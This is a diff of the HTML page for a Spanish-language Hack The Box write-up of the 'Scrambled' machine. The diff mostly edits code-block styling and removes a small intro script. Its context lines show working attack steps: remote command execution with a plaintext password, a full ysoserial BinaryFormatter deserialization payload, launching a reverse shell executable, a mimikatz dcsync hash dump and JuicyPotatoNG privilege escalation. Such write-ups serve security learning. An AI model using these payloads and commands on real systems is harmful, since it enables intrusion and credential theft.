@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -284,12 +283,12 @@ Impacket v0.11.0 - Copyright 2023 Fortra
 </code></pre></div></div><br>
 
 <p class="plain-text">Buscamos el <code class="language-plaintext highlighter-rouge">error</code> y en una discusion de <code class="language-plaintext highlighter-rouge">github</code> encontramos la <a href="https://github.com/fortra/impacket/issues/1206">solucion</a> al problema, esta es cambiar simplemente <code class="language-plaintext highlighter-rouge">getMachineName()</code> por <code class="language-plaintext highlighter-rouge">kdcHost</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="o">if </span><span class="p">self.__doKerberos:
     target </span><span class="o">= </span><span class="p">self.getMachineName()  </span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="o">if </span><span class="p">self.__doKerberos:
    target </span><span class="o">= </span><span class="p">self.__kdcHost  </span>
 </code></pre></div></div><br>
@@ -489,7 +488,7 @@ SQL></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ya que es un usuario del dominio desde la <code class="language-plaintext highlighter-rouge">shell</code> de sqlsvc definimos la <code class="language-plaintext highlighter-rouge">credencial</code> de <code class="language-plaintext highlighter-rouge">MiscSvc</code>, con ella usando <code class="language-plaintext highlighter-rouge">Invoke-Command</code> podemos ejecutar comandos</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Windows\system32> </span><span class="ve">$SecPassword </span><span class="c1">= </span><span class="am">ConvertTo-SecureString </span><span class="az">'ScrambledEggs9900' </span><span class="c1">-AsPlainText -Force</span><span class="p">
 PS C:\Windows\system32> </span><span class="ve">$Cred </span><span class="c1">= </span><span class="am">New-Object </span><span class="p">System.Management.Automation.PSCredential(</span><span class="az">'scrm.local\MiscSvc'</span><span class="p">, </span><span class="ve">$SecPassword</span><span class="p">)  
 PS C:\Windows\system32> </span><span class="am">Invoke-Command </span><span class="c1">-ComputerName </span><span class="p">dc1 </span><span class="c1">-Credential </span><span class="ve">$Cred </span><span class="c1">-Command </span><span class="p">{ </span><span class="am">whoami</span><span class="p"> }
@@ -498,7 +497,7 @@ PS C:\Windows\system32></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Nos devuelve el output como el usuario <code class="language-plaintext highlighter-rouge">miscsvc</code>, asi que simplemente podemos ejecutar el <code class="language-plaintext highlighter-rouge">shell.exe</code> que hemos subido antes para enviarnos una <code class="language-plaintext highlighter-rouge">powershell</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Windows\system32> </span><span class="am">Invoke-Command </span><span class="c1">-ComputerName </span><span class="p">dc1 </span><span class="c1">-Credential </span><span class="ve">$Cred </span><span class="c1">-Command </span><span class="p">{ </span><span class="am">cmd </span><span class="p">/c C:\ProgramData\shell.exe }  </span>
 </code></pre></div></div><br>
 
@@ -518,7 +517,7 @@ PS C:\Users\miscsvc\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Otra forma es mediante <code class="language-plaintext highlighter-rouge">winrm</code>, sin embargo ya que la autenticacion <code class="language-plaintext highlighter-rouge">NTLM</code> esta deshabilitada para autenticarnos por <code class="language-plaintext highlighter-rouge">kerberos</code> es necesario configurar el <code class="language-plaintext highlighter-rouge">realm</code> <code class="language-plaintext highlighter-rouge">SCRM.LOCAL</code> el cual se agrega desde el archivo <code class="language-plaintext highlighter-rouge">/etc/krb5.conf</code> en los realms</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="ini"><div class="highlight"><pre class="highlight">
 <code><span class="p">[realms]
 	SCRM.LOCAL = {
 		kdc = dc1.scrm.local
@@ -553,7 +552,7 @@ PS C:\Users\miscsvc\Documents></span>
 <br><h3 class="post-title">Shell - Administrator</h3><br>
 
 <p class="plain-text">Enumerando el equipo en el directorio <code class="language-plaintext highlighter-rouge">C:\Shares</code> encontramos las carpetas de todos los <code class="language-plaintext highlighter-rouge">recursos</code> que se comparten por smb, aun nos falta enumerar el recurso <code class="language-plaintext highlighter-rouge">IT</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Shares> </span><span class="am">dir</span><span class="p">
 
     Directory: C:\Shares
@@ -570,7 +569,7 @@ PS C:\Shares></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Dentro de algunos directorio en <code class="language-plaintext highlighter-rouge">IT</code> nos encontramos con un archivo <code class="language-plaintext highlighter-rouge">exe</code> y un <code class="language-plaintext highlighter-rouge">dll</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Shares\IT\Apps\Sales Order Client> </span><span class="am">dir</span><span class="p">
 
     Directory: C:\Shares\IT\Apps\Sales Order Client
@@ -601,7 +600,7 @@ Type help for list of commands
 <a href="/hackthebox/scrambled/5.png" target="_blank"><div><p><img src="/hackthebox/scrambled/5.png"></p></div></a>
 
 <p class="plain-text">Analizemos un poco el codigo en este caso la función <code class="language-plaintext highlighter-rouge">UploadNewOrder</code> que realiza algunas validaciones, despues llama a <code class="language-plaintext highlighter-rouge">UploadOrder</code> de Client con un argumento</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cs"><div class="highlight"><pre class="highlight">
 <code><span class="o">private </span><span class="no">void </span><span class="na">UploadNewOrder</span><span class="p">(</span><span class="no">object </span><span class="ra">NewOrder</span><span class="p">)
 {
 	</span><span class="no">string </span><span class="p">errorMessage </span><span class="o">= </span><span class="no">string</span><span class="p">.Empty;
@@ -621,7 +620,7 @@ Type help for list of commands
 </code></pre></div></div><br>
 
 <p class="plain-text">Veamos que hace la función <code class="language-plaintext highlighter-rouge">UploadOrder</code>, lo interesante en este metodo es que toma el argumento que es <code class="language-plaintext highlighter-rouge">NewOrder</code> y usa <code class="language-plaintext highlighter-rouge">SerializeToBase64()</code> para serializarlo</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cs"><div class="highlight"><pre class="highlight">
 <code><span class="o">public </span><span class="no">void </span><span class="na">UploadOrder</span><span class="p">(</span><span class="na">SalesOrder </span><span class="ra">NewOrder</span><span class="p">)
 {
 	</span><span class="o">try</span><span class="p">
@@ -646,7 +645,7 @@ Type help for list of commands
 </code></pre></div></div><br>
 
 <p class="plain-text">Entonces vamos con <code class="language-plaintext highlighter-rouge">SerializeToBase64()</code>, podemos ver que para serializar la data que recibe usa <code class="language-plaintext highlighter-rouge">BinaryFormatter</code> que es vulnerable a un ataque de deserialización</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cs"><div class="highlight"><pre class="highlight">
 <code><span class="o">public </span><span class="no">string </span><span class="na">SerializeToBase64</span><span class="p">()
 {
 	</span><span class="na">BinaryFormatter </span><span class="p">binaryFormatter </span><span class="o">= new </span><span class="na">BinaryFormatter</span><span class="p">();
@@ -662,7 +661,7 @@ Type help for list of commands
 </code></pre></div></div><br>
 
 <p class="plain-text">Todo esto lo corre el exe desde el puerto <code class="language-plaintext highlighter-rouge">4411</code> que esta abierto en la maquina</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cs"><div class="highlight"><pre class="highlight">
 <code><span class="o">public </span><span class="p">ScrambleNetClient()
 {
 	this.Server </span><span class="o">= </span><span class="no">string</span><span class="p">.Empty;  
@@ -671,7 +670,7 @@ Type help for list of commands
 </code></pre></div></div><br>
 
 <p class="plain-text">Usaremos <a href="https://github.com/pwntester/ysoserial.net">ysoserial</a> para crear una data en <code class="language-plaintext highlighter-rouge">base64</code> en el formato <code class="language-plaintext highlighter-rouge">BinaryFormatter</code> con su respectivo <code class="language-plaintext highlighter-rouge">gadget</code>, como comando ejecutaremos el <code class="language-plaintext highlighter-rouge">shell.exe</code> de antes</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\CTF\ysoserial> </span><span class="am">.\ysoserial.exe </span><span class="c1">-f </span><span class="p">BinaryFormatter </span><span class="c1">-g </span><span class="p">AxHostState </span><span class="c1">-o </span><span class="p">base64 </span><span class="c1">-c </span><span class="az">"C:\ProgramData\shell.exe"</span><span class="p">
 AAEAAAD/////AQAAAAAAAAAMAgAAAFdTeXN0ZW0uV2luZG93cy5Gb3JtcywgVmVyc2lvbj00LjAuMC4wLCBDdWx0dXJlPW5ldXRyYWwsIFB1YmxpY0tleVRva2VuPWI3N2E1YzU2MTkzNGUwODkFAQAAACFTeXN0ZW0uV2luZG93cy5Gb3Jtcy5BeEhvc3QrU3RhdGUBAAAAEVByb3BlcnR5QmFnQmluYXJ5BwICAAAACQMAAAAPAwAAAKUDAAACAAEAAAD/////AQAAAAAAAAAMAgAAAF5NaWNyb3NvZnQuUG93ZXJTaGVsbC5FZGl0b3IsIFZlcnNpb249My4wLjAuMCwgQ3VsdHVyZT1uZXV0cmFsLCBQdWJsaWNLZXlUb2tlbj0zMWJmMzg1NmFkMzY0ZTM1BQEAAABCTWljcm9zb2Z0LlZpc3VhbFN0dWRpby5UZXh0LkZvcm1hdHRpbmcuVGV4dEZvcm1hdHRpbmdSdW5Qcm9wZXJ0aWVzAQAAAA9Gb3JlZ3JvdW5kQnJ1c2gBAgAAAAYDAAAAxwU8P3htbCB2ZXJzaW9uPSIxLjAiIGVuY29kaW5nPSJ1dGYtMTYiPz4NCjxPYmplY3REYXRhUHJvdmlkZXIgTWV0aG9kTmFtZT0iU3RhcnQiIElzSW5pdGlhbExvYWRFbmFibGVkPSJGYWxzZSIgeG1sbnM9Imh0dHA6Ly9zY2hlbWFzLm1pY3Jvc29mdC5jb20vd2luZngvMjAwNi94YW1sL3ByZXNlbnRhdGlvbiIgeG1sbnM6c2Q9ImNsci1uYW1lc3BhY2U6U3lzdGVtLkRpYWdub3N0aWNzO2Fzc2VtYmx5PVN5c3RlbSIgeG1sbnM6eD0iaHR0cDovL3NjaGVtYXMubWljcm9zb2Z0LmNvbS93aW5meC8yMDA2L3hhbWwiPg0KICA8T2JqZWN0RGF0YVByb3ZpZGVyLk9iamVjdEluc3RhbmNlPg0KICAgIDxzZDpQcm9jZXNzPg0KICAgICAgPHNkOlByb2Nlc3MuU3RhcnRJbmZvPg0KICAgICAgICA8c2Q6UHJvY2Vzc1N0YXJ0SW5mbyBBcmd1bWVudHM9Ii9jIEM6XFByb2dyYW1EYXRhXHNoZWxsLmV4ZSIgU3RhbmRhcmRFcnJvckVuY29kaW5nPSJ7eDpOdWxsfSIgU3RhbmRhcmRPdXRwdXRFbmNvZGluZz0ie3g6TnVsbH0iIFVzZXJOYW1lPSIiIFBhc3N3b3JkPSJ7eDpOdWxsfSIgRG9tYWluPSIiIExvYWRVc2VyUHJvZmlsZT0iRmFsc2UiIEZpbGVOYW1lPSJjbWQiIC8+DQogICAgICA8L3NkOlByb2Nlc3MuU3RhcnRJbmZvPg0KICAgIDwvc2Q6UHJvY2Vzcz4NCiAgPC9PYmplY3REYXRhUHJvdmlkZXIuT2JqZWN0SW5zdGFuY2U+DQo8L09iamVjdERhdGFQcm92aWRlcj4LCw==  
 PS C:\CTF\ysoserial>}</span>
@@ -701,7 +700,7 @@ PS C:\Windows\system32></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Solo como extra con <code class="language-plaintext highlighter-rouge">mimikatz</code> haremos un <code class="language-plaintext highlighter-rouge">dcsync</code> para dumpear los hashes del <code class="language-plaintext highlighter-rouge">ntds</code>, en este caso simplemente nos interesa el <code class="language-plaintext highlighter-rouge">NT</code> del usuario <code class="language-plaintext highlighter-rouge">Administrator</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">.\mimikatz.exe </span><span class="az">'lsadump::dcsync /domain:scrm.local /user:Administrator' </span><span class="p">exit
 
   .#####.   mimikatz 2.2.0 (x64) #18362 Feb 29 2020 11:13:36
@@ -842,7 +841,7 @@ SQL></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Mirando los <code class="language-plaintext highlighter-rouge">privilegios</code> desde la shell del usuario <code class="language-plaintext highlighter-rouge">sqlsvc</code> podemos ver que tiene el privilegio <code class="language-plaintext highlighter-rouge">SeImpersonatePrivilege</code> que nos permite <code class="language-plaintext highlighter-rouge">suplantar</code> a un usuario</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Windows\system32> </span><span class="am">whoami </span><span class="p">/priv
 
 PRIVILEGES INFORMATION
@@ -862,7 +861,7 @@ PS C:\Windows\system32></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Podemos simplemente usar <a href="https://github.com/antonioCoco/JuicyPotatoNG">JuicyPotatoNG</a> para ejecutar el archivo <code class="language-plaintext highlighter-rouge">shell.exe</code> que subimos antes el cual nos enviara una powershell como <code class="language-plaintext highlighter-rouge">nt authority\system</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">.\JuicyPotatoNG.exe </span><span class="c1">-t </span><span class="p">* </span><span class="c1">-p</span><span class="p"> shell.exe
 
          JuicyPotatoNG
